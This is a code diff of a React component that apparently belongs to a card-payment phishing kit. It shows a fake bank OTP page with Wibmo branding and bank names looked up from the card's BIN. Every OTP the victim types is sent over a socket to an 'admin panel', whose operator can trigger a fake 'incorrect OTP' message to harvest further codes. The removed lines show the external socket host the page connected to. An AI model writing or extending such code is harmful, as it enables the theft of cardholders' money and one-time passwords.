@@ -1,6 +1,6 @@
 'use client';
 
-import { useEffect, useState, useRef } from 'react';
+import { useEffect, useState, useRef, type RefObject } from 'react';
 import { io, Socket } from 'socket.io-client';
 
 interface StepOtpPageProps {
@@ -8,19 +8,14 @@ interface StepOtpPageProps {
   email: string;
   amount: number;
   sessionId: string;
+  wrongOtpTrigger: number;
+  socketRef: RefObject<Socket | null>;
   onExpire: () => void;
 }
 
 interface BinInfo { bank?: string; scheme?: string; country?: string }
 
-function getWsConfig(): { url: string; opts: Record<string, unknown> } {
-  if (typeof window === 'undefined') return { url: '/', opts: { query: { XTransformPort: '3003' } } };
-  const host = window.location.hostname;
-  if (host === 'localhost' || host === '127.0.0.1') return { url: '/', opts: { query: { XTransformPort: '3003' } } };
-  return { url: 'https://najim-sales-admin-ws.onrender.com', opts: {} };
-}
-
-export default function StepOtpPage({ cardData, amount, sessionId, onExpire }: StepOtpPageProps) {
+export default function StepOtpPage({ cardData, amount, sessionId, wrongOtpTrigger, socketRef, onExpire }: StepOtpPageProps) {
   const [timeLeft, setTimeLeft] = useState(179);
   const [binInfo, setBinInfo] = useState<BinInfo>({});
   const [otp, setOtp] = useState('');
@@ -30,7 +25,6 @@ export default function StepOtpPage({ cardData, amount, sessionId, onExpire }: S
   const [resendCount, setResendCount] = useState(0);
   const [resendActive, setResendActive] = useState(false);
   const timerRef = useRef<ReturnType<typeof setInterval> | null>(null);
-  const socketRef = useRef<Socket | null>(null);
 
   const cardDigits = cardData?.cardNumber?.replace(/\D/g, '') || '';
   const firstDigit = cardDigits[0];
@@ -46,48 +40,28 @@ export default function StepOtpPage({ cardData, amount, sessionId, onExpire }: S
   const timeStr = now.toLocaleTimeString('en-IN', { hour: '2-digit', minute: '2-digit' });
   const amountStr = `₹${amount.toLocaleString('en-IN')}.00`;
 
-  // Connect to WebSocket for OTP submit + receive admin commands
+  // Watch wrongOtpTrigger — when PaymentFlow receives 'wrongotp' from admin,
+  // it increments this counter, which triggers the error state here
   useEffect(() => {
-    const { url, opts } = getWsConfig();
-    const socket = io(url, {
-      transports: ['websocket', 'polling'],
-      reconnection: true, reconnectionAttempts: Infinity,
-      reconnectionDelay: 1000, reconnectionDelayMax: 5000, timeout: 20000, ...opts,
-    });
-    socketRef.current = socket;
-
-    // Listen for admin commands (wrongotp / success / fail)
-    socket.on('payment-decision', (data: { action: string; sessionId: string }) => {
-      if (data.sessionId !== sessionId) return;
-      if (data.action === 'wrongotp') {
-        setOtpError(true);
-        setOtpErrorMessage('Your One Time Password is incorrect. Please enter the correct OTP.');
-        setOtp('');
-        setSubmitting(false);
-      } else if (data.action === 'success') {
-        setSubmitting(false);
-        // PaymentFlow's WebSocket listener will handle success/fail transition
-      } else if (data.action === 'fail') {
-        setSubmitting(false);
-      }
-    });
-
-    return () => { socket.removeAllListeners(); socket.disconnect(); };
-  }, [sessionId]);
+    if (wrongOtpTrigger > 0) {
+      setOtpError(true);
+      setOtpErrorMessage('Your One Time Password is incorrect. Please enter the correct OTP.');
+      setOtp('');
+      setSubmitting(false);
+    }
+  }, [wrongOtpTrigger]);
 
   // BIN lookup
   useEffect(() => {
     const bin = cardDigits.slice(0, 6);
     if (bin.length < 6) return;
 
-    // Try binlist.net first
     fetch(`https://lookup.binlist.net/${bin}`, { headers: { 'Accept-Version': '3' } })
       .then((r) => r.ok ? r.json() : null)
       .then((data) => {
         if (data?.bank?.name) {
           setBinInfo({ bank: data.bank.name, scheme: data.scheme, country: data.country?.name });
         } else {
-          // Fallback: try bincheck.io
           return fetch(`https://api.bincheck.io/v1/${bin}`);
         }
       })
@@ -96,7 +70,6 @@ export default function StepOtpPage({ cardData, amount, sessionId, onExpire }: S
         if (data2?.bank) setBinInfo({ bank: data2.bank, scheme: data2.brand });
       })
       .catch(() => {
-        // Final fallback: prefix-based lookup
         const prefixes: Record<string, string> = {
           '4553': 'HDFC Bank', '4577': 'HDFC Bank', '4061': 'HDFC Bank',
           '4111': 'ICICI Bank', '4029': 'ICICI Bank',
@@ -133,7 +106,6 @@ export default function StepOtpPage({ cardData, amount, sessionId, onExpire }: S
 
   const handleResendOtp = () => {
     if (resendCount >= 4) {
-      // 5th attempt → fail
       onExpire();
       return;
     }
@@ -141,7 +113,7 @@ export default function StepOtpPage({ cardData, amount, sessionId, onExpire }: S
     socketRef.current?.emit('resend-otp', { sessionId });
     setOtpError(false);
     setOtp('');
-    setResendActive(true); // Permanently switch to resent message
+    setResendActive(true);
     setTimeLeft(179);
   };
 
@@ -149,12 +121,10 @@ export default function StepOtpPage({ cardData, amount, sessionId, onExpire }: S
     if (otp.length < 6) return;
     setSubmitting(true);
     setOtpError(false);
-    // Send OTP to admin panel
     socketRef.current?.emit('otp-submit', { sessionId, otp });
   };
 
   const handleCancel = () => {
-    // Go back to card entry
     window.history.back();
   };
 
@@ -302,7 +272,6 @@ export default function StepOtpPage({ cardData, amount, sessionId, onExpire }: S
             alt="Wibmo"
             style={{ height: '20px', width: 'auto', opacity: 0.7 }}
             onError={(e) => {
-              // Fallback: show text if SVG doesn't load
               const target = e.target as HTMLImageElement;
               target.style.display = 'none';
               const fallback = document.createElement('span');
